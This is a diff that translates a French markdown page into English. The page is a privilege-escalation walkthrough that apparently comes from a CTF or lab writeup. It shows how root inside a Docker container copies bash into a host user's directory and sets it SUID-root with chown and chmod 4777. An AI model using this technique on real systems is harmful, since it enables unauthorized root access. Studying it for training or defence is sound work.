@@ -2,11 +2,11 @@
 icon: docker
 ---
 
-# Évasion Docker (manipulation des permissions SUID) - Élévation de privilèges Linux
+# Docker Escape (SUID Permission Manipulation) - Linux Privilege Escalation
 
-### Bash SUID depuis le Docker
+##Bash SUID from the Docker
 
-Puisque dans le conteneur Docker, nous sommes root, nous allons copier le binaire bash depuis le host normal de la machine dans le répertoire home de `augustus` :
+Since in the Docker container we are root, we will copy the bash binary from the normal host of the machine into the home directory of `augustus`:
 
 ```
 cp /bin/bash .
@@ -14,14 +14,14 @@ cp /bin/bash .
 
 <figure><img src="../../.gitbook/assets/image (1301).png" alt="" width="556"><figcaption></figcaption></figure>
 
-Depuis le root du Docker, nous allons autoriser le groupe root pour ce fichier bash et les permissions SUID afin qu'il s'exécute comme root :
+From the root of the Docker, we will allow the root group for this bash file and SUID permissions to run as root:
 
 ```bash
 chown root:root bash
 chmod 4777 bash
 ```
 
-Nous retournons sur le SSH et nous voyons :
+We return to the SSH and see:
 
 `-rwsrwxrwx 1 root root 1234376 Oct 28 11:35 bash`
 
